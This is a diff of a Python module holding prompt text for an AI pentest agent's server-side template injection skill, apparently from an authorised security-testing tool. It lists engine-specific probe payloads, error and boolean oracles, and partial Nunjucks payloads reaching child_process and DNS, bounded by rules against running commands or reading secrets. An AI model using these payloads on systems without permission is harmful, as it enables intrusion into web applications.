@@ -27,12 +27,11 @@ from .route_exposure_shared import escape
 TEMPLATE_INJECTION_TOOLS = """
 ## ATTACK SKILL: TEMPLATE AND EXPRESSION INJECTION
 
-The server evaluates text the caller sent, inside a template engine, an expression language
-or a JavaScript evaluator. Prove it with a value only the server could have computed, name
-the engine, and stop at one harmless fact. Do Part A (recon's findings), then Part B (fields
-you find yourself).
+The server evaluates the caller's text in a template engine, an expression language or a
+JavaScript evaluator. Prove it with a value only the server could have computed, name the
+engine, and stop at one harmless fact. Do Part A, then Part B.
 
-### Settings for this project (set by the operator)
+### Settings
 ```
 Command step:      {ti_exec_state}
 Stored step:       {ti_stored_state}
@@ -47,7 +46,7 @@ would have tested. The request budget wins over every count in the steps.
 1. No operating system command on the target, in any form, unless the command step is ON.
 2. Never run `sqlmap --ssti`, sstimap with anything but `-e eval_generic`, or nuclei's SSTI
    templates as a set: each one runs a shell command on the target to prove itself. The
-   command step, when it is on, allows one command you write yourself, never a scanner.
+   command step, when ON, allows one command you write yourself, never a scanner.
 3. Never read a secret. From `config`, an environment or a context take names, counts and
    lengths. If a value shows anyway, do not repeat it: write "a value of N characters under
    the key NAME". File contents and environment values are never the proof.
@@ -70,18 +69,18 @@ Run this with `query_graph`:
 MATCH (v:Vulnerability {source:'nuclei'})
 WHERE (v.category = 'ssti' OR 'ssti' IN v.tags)
   AND NOT (:ChainFinding)-[:CONFIRMS]->(v)
-RETURN v.id AS id, v.template_id AS template, v.name AS name, v.severity AS severity,
-       v.matched_at AS matched_at, v.fuzzing_method AS method, v.fuzzing_parameter AS parameter,
+RETURN v.id AS id, v.template_id AS template, v.matched_at AS matched_at,
+       v.fuzzing_method AS method, v.fuzzing_parameter AS parameter,
        v.fuzzing_position AS position, v.tags AS tags
 ORDER BY CASE WHEN v.fuzzing_parameter IS NOT NULL THEN 0 ELSE 1 END, v.id LIMIT 20
 ```
 - Copy each `id` exactly: the record step needs it.
-- A row with a `parameter`: test that field by hand with the oracles below.
-- A row without one is a product check: `template` names the product. Test the fields of that
-  page; an exploit for a known CVE belongs to `cve_exploit`.
+- A row with a `parameter`: test that field with the oracles below.
+- A row without one is a product check, named in `template`: test the fields of that page. An
+  exploit for a known CVE belongs to `cve_exploit`.
 - Never re-run the template that made the row: several run a command on the target.
 - A row tagged `csti` counts only if the RAW response holds the product.
-- No rows: say "recon has no SSTI finding" and go to Part B.
+- No rows: say so and go to Part B.
 """
 
 # =============================================================================
@@ -91,8 +90,7 @@ TEMPLATE_INJECTION_FIND_SURFACE = r"""
 ## PART B - FIND THE FIELD
 
 Look in captured traffic first (`proxy_brain`, read verbs: `redamon.params()`,
-`redamon.search(...)`), then in the graph, then in the pages. Names that often reach an
-evaluator:
+`redamon.search(...)`), then the graph, then the pages. Likely names:
 ```cypher
 MATCH (e:Endpoint)-[:HAS_PARAMETER]->(p:Parameter)
 WHERE toLower(p.name) =~ '.*(templ|tmpl|preview|subject|signature|greeting|formula|expr|rule).*'
@@ -100,7 +98,7 @@ RETURN e.baseurl AS base, e.path AS path, e.method AS method,
        collect(DISTINCT p.name + ' (' + coalesce(p.position, '?') + ')')[..10] AS fields
 ORDER BY size(fields) DESC, base, path LIMIT 40
 ```
-Try them in this order:
+In this order:
 1. Email or notification subject, body, signature, and above all their PREVIEW.
 2. Formula, pricing, rule, filter, workflow or JSONPath field: an evaluator by design
    (JavaScript, SpEL, MVEL). A stored value that starts with `=` may be evaluated later.
@@ -108,8 +106,8 @@ Try them in this order:
 4. View, theme, layout or language name, in a header too: Thymeleaf resolves it as an
    expression.
 5. An error page, greeting, report, invoice or export that prints a name.
-6. A JSON field that is normally a string and also accepts an object: a template engine may
-   take the object as a parsed template. A lead to name, there is no safe probe for it here.
+6. A JSON string field that also accepts an object: an engine may take it as a parsed template.
+   A lead to name, there is no safe probe for it here.
 """
 
 # =============================================================================
@@ -118,36 +116,40 @@ Try them in this order:
 TEMPLATE_INJECTION_ORACLES = r"""
 ## THE ORACLES (quietest first)
 
-In every payload `A*B` stands for your two numbers, `P` for their product, `Q` for P+1.
-Replace those letters and nothing else: small changes make an engine silent. One probe per
-call, and read the RAW response:
+Put your two numbers for `A` and `B`, their product for `P`, P+1 for `Q`. Change nothing else, or
+the engine may stay silent. `A*B` is sent unsolved, like `1337*7919`, never as 10587703: a product
+you typed proves nothing. One probe per call, one per second, never two in one plan_tools wave: they
+leave together. Read the RAW response before the next:
 ```
 execute_curl({"args": "-s -i -G 'https://app.example.com/search' --data-urlencode 'q={{1337*7919}}'"})
 ```
 A JSON body or a payload full of quotes: one `requests` call in `execute_code`, `json=` for JSON,
-`params=` or `data=` for a plain field; print the status, the length and the 200 characters
-around the product. `execute_code` does not carry the project's login. For a page behind it,
-write the body to a file there (`NAME`: a random word, your chats share `/tmp`) and send the file:
+`params=` or `data=` for a plain field; print status, length and the 200 characters around the
+product. `execute_code` does not carry the project's login. For a page behind it, write the body to
+a file there (`NAME`: a random word, your chats share `/tmp`) and send the file:
 ```
 execute_curl({"args": "-s -i -H 'Content-Type: application/json' --data-binary @/tmp/NAME.json 'https://app.example.com/api/preview'", "use_session": true})
 ```
-Keep the header: without it the server may not read the JSON, and every probe looks refused. A
-plain field from a file: `--data-urlencode 'q@/tmp/NAME.txt'`.
+Keep the header: without it every probe may look refused. A plain field:
+`--data-urlencode 'q@/tmp/NAME.txt'`.
 
 **Which engine first.** Python: Jinja2. PHP: Twig. Java: FreeMarker, Velocity, SpEL, OGNL.
-Ruby: ERB. Node: JavaScript, Handlebars. Unknown: the `page` line of each, one at a
-time, then the `error` line of each, until the answer changes: go on with that engine.
+Ruby: ERB. Node: JavaScript, Handlebars. Unknown: the `page` line of each, then the `error`
+line of each, until the answer changes: go on with that engine.
 
-0. Baseline: the normal request twice. Drop the first answer (cache, session start).
+0. Baseline: the normal request twice. Drop the first answer.
 1. **In the page**: send `page`. P is in the answer: repeat with new numbers. Level 2.
 2. **In an error**: no P in the page. Send `error`, even if no exception showed so far: `page`
-   succeeds in silence, `error` is made to fail. P is inside the message: repeat with new
-   numbers. Level 2.
-3. **True or false**: `error` gave no P, or your result is turned into a number or a flag. Send
-   `ok`, `fail`, `ok`, `fail` and compare status, length, redirect and headers, then do the
-   same with new numbers. Both pairs repeat: level 2. One pair is level 1. Each `fail` is a
-   server error: at most 10 per field.
+   succeeds in silence. P is inside the message: repeat with new numbers. Level 2.
+3. **True or false**: `error` gave no P. Send `ok`, `fail`, `ok`, `fail` and compare status,
+   length, redirect and headers, then again with new numbers. Both pairs repeat: level 2.
+   One pair is level 1: do not record it. Each `fail` is a server error: at most 10 per field.
 4. **Nothing changes**: the out-of-band step when it is ON, else "not proven" and why.
+5. **The page hides the `fact`** (it shows only a number, a flag or an error): put it where the
+   product was in `error`, the message prints it. No text: stay at level 2. Jinja2
+   `{{ {}[joiner].x }}`, JavaScript `''['x'][process.version]`, in a vm
+   `''['x'][this.constructor.constructor('return process.version')()]`. A number that names the
+   version (24) counts as the fact.
 
 ```
 Jinja2, its sandbox too
@@ -160,8 +162,8 @@ Twig (its sandbox refuses `error` and `constant`: use `page`, or `ok` and `fail`
   page   {{A*B}}
   error  {{ include("x"~(A*B)) }}
   ok     {{ 1%(A*B==P) }}          fail  {{ 1%(A*B==Q) }}
-  fact   {{ _context|keys|join(',') }} names; {{ constant('Twig\\Environment::VERSION') }} (the
-         server must receive both backslashes)
+  fact   {{ _context|keys|join(',') }} names; {{ constant('Twig\\Environment::VERSION') }} (both
+         backslashes must arrive)
 FreeMarker
   page   ${(A*B)?c}
   error  ${("x"+(A*B)?c)?number}
@@ -191,34 +193,29 @@ JavaScript (bare)
   error  ''['x'][A*B]
   ok     [''][0+!(A*B==P)].length      fail  [''][0+!(A*B==Q)].length
   fact   process.version; in a vm: this.constructor.constructor('return process.version')()
-         A page that shows only numbers hides both: put the fact in `error`, in a vm
-         ''['x'][this.constructor.constructor('return process.version')()]
-Handlebars (no arithmetic, no error or pair form: the length of a string is the product)
+Handlebars (no arithmetic, no error or pair: the length of a string is the product)
   page   {{#with "abcde"}}{{length}}{{/with}} prints 5. Use 30 to 90 letters and two
          different lengths: a small number is on every page
   fact   {{#each this}}{{@key}} {{/each}} names
 ```
-When only an error shows, put the fact where the product was in `error`:
-`''['x'][process.version]`, in Jinja2 `{{ {}[joiner].x }}`.
 
 ### Proof levels
 1. An engine error, or a break only template syntax causes: a lead, never a finding.
-2. A product the server computed, twice with different numbers, or two pairs that repeat:
-   record it.
+2. A product the server computed, twice with different numbers, or two pairs that repeat.
 3. Level 2, the engine named and one `fact`: a COMPLETE finding. Stop here. An engine with no
    `fact` line needs only its name: do not look for a fact.
 4. One harmless command: only through the command step.
 
 ### Before you record: rule these out
-- P was already in the baseline, or the page prints your text back: P must be new, and it
-  must stand where `A*B` was sent.
+- P was already in the baseline, or the page prints your text back: P must be new, and stand
+  where `A*B` was sent.
 - An error that quotes your input proves nothing unless it carries P.
 - The browser computed it (Angular, Vue): P must be in the raw response.
 - A filter answers 500 to `{ } ( ) $ %`: then `ok` fails too. That is a filter, not an engine.
 - The field is a calculator: arithmetic is its job. Ask for a type, a property or a version.
 - FreeMarker and SpEL may print `10,587,703`: search for the product with separators too.
-- `1/0` gives `Infinity` in JavaScript and only a warning in PHP 7: use the pair of the
-  engine, never a division you invent.
+- `1/0` is `Infinity` in JavaScript, a warning in PHP 7: use the pair of the engine, never a
+  division you invent.
 """
 
 # =============================================================================
@@ -461,11 +458,11 @@ Nunjucks         {{ range.constructor("return process.getBuiltinModule('child_pr
   and Pebble have no form here.
   Do not hunt for a bypass: level 3 is the finding, and your final answer says why the command
   did not run.
-- **Record it as its OWN entry**, after the confirmation: `finding_type: "exploit_success"`,
-  `severity: "critical"`, the output of `id` as evidence, and NO `related_finding_ids` (they
-  would be lost). Repeat the confirmation's `weakness` ("ssti", not "rce"), `url`,
-  `http_method` and `parameter`, here and in `exploit_details`: with the same four values the
-  board marks that finding proven, with another one it opens a second finding.
+- **Record it as its OWN entry**, the only second one a bug gets, after the confirmation:
+  `finding_type: "exploit_success"`, `severity: "critical"`, the output of `id` as evidence, and NO
+  `related_finding_ids` (they would be lost). Repeat the confirmation's `weakness` ("ssti", not
+  "rce"), `url`, `http_method` and `parameter`, here and in `exploit_details`: with the same four
+  values the board marks that finding proven, with another one it opens a second finding.
 """
 
 # =============================================================================
@@ -489,29 +486,33 @@ Nunjucks   {{ range.constructor("process.getBuiltinModule('dns').lookup('nunjuck
 TEMPLATE_INJECTION_RECORD = r"""
 ## RECORD THE PROOF, THEN VERIFY IT
 
-`chain_findings` is a field of your output_analysis, not a tool or a next step. Fill it IN THE
-SAME RESPONSE that reads the level 2 proof:
+`chain_findings` is a field of output_analysis, not a tool. ONE entry per bug, none for a
+half-done proof (one product, one pair). Write it IN THE SAME RESPONSE that reads the `fact`, or
+level 2 when no `fact` can be read:
 - `finding_type`: "vulnerability_confirmed", never the default "custom".
-- `confidence`: 85 for a product, 80 for pairs.
+- `confidence`: 85 for a product, 80 for pairs. No `fact` raises it.
 - `severity`: "high" when a type, `process` or the whole language is reachable, "medium" when
   only arithmetic is.
-- `weakness`: "ssti", for JavaScript too: another word later makes a second finding.
+- `weakness`: "ssti", for JavaScript too.
 - `cwe_ids`: CWE-1336 template, CWE-917 expression language, CWE-95 JavaScript or `eval`.
 - `url`, `http_method`, `parameter`: the page without its values, the method, the field name.
-- `related_finding_ids`: in Part A the exact recon id; in Part B leave it out.
+- `related_finding_ids`: in Part A each exact recon id it proves; in Part B leave it out.
 - `title`: "Server-side template injection (error-based, Jinja2) in signature".
-- `evidence`: the requests and answers of BOTH confirmations, and no secret value.
+- `evidence`: the requests and answers of BOTH confirmations and the `fact`, no secret value.
 
-Before action="complete", check that it was written:
+Before action="complete", check it with these exact queries:
 - Part A: `MATCH (cf:ChainFinding)-[:CONFIRMS]->(v:Vulnerability {id:'<ID>'}) RETURN cf.finding_type`
-- Part B: `MATCH (cf:ChainFinding {finding_type:'vulnerability_confirmed'}) WHERE cf.created_at > datetime() - duration('PT15M') RETURN cf.title, cf.evidence ORDER BY cf.created_at DESC LIMIT 5`
+- Part B: `MATCH (cf:ChainFinding {finding_type:'vulnerability_confirmed'}) WHERE cf.created_at > datetime() - duration('PT9H') RETURN cf.title, cf.evidence ORDER BY cf.created_at DESC LIMIT 20`
 
-No row: put the entry in your NEXT response, with the exact id. Say "recorded" only after a row
-came back.
+Your entry is there: done. Read only its title and evidence: `weakness`, `url` and `parameter` go to
+the board. Write no second one, not to complete it, not with action="complete": later news goes in
+your final answer.
+Not there: put it in your NEXT response, with the exact id. Say "recorded" only after its row came
+back.
 
 **Dead ends.** Only the browser evaluates it: action="switch_skill" to `xss`. The input reaches a
-shell: `rce`. Serialized bytes: `deserialization`. If that skill is not enabled, name the lead in
-your final answer. List what stayed "not proven" with what you tried.
+shell: `rce`. Serialized bytes: `deserialization`. If that skill is off, name the lead in your
+final answer. List what stayed "not proven" with what you tried.
 """
 
 # =============================================================================
@@ -549,14 +550,14 @@ _BY_SETTING = "DISABLED by the project setting"
 _BY_STEALTH = "DISABLED in stealth mode"
 _NO_KALI = "DISABLED: kali_shell is not available"
 
-_BUDGET = ("at most 20 manual requests per field, one per second, and at most 15 fields before "
-           "you report what you have")
+_BUDGET = ("at most 20 manual requests per field, one per second (only `ok` and `fail` may share a "
+           "script, `time.sleep(1)` between them), and at most 15 fields before you report what you have")
 # STEALTH_MODE_RULES stops the agent at "more than 3 HTTP requests" without a person's word,
 # and a boolean proof needs more than that.
 _BUDGET_STEALTH = (
     "stealth: at most 3 requests per field, a command included, one at a time. Take the baseline "
     "from captured traffic when it exists. Two products with different numbers are enough. A "
-    "true/false check needs more than 3 requests: send one pair, then stop and use "
+    "true/false check needs more: send one pair, then stop and use "
     "action=\"ask_user\" before the second pair")
 
 
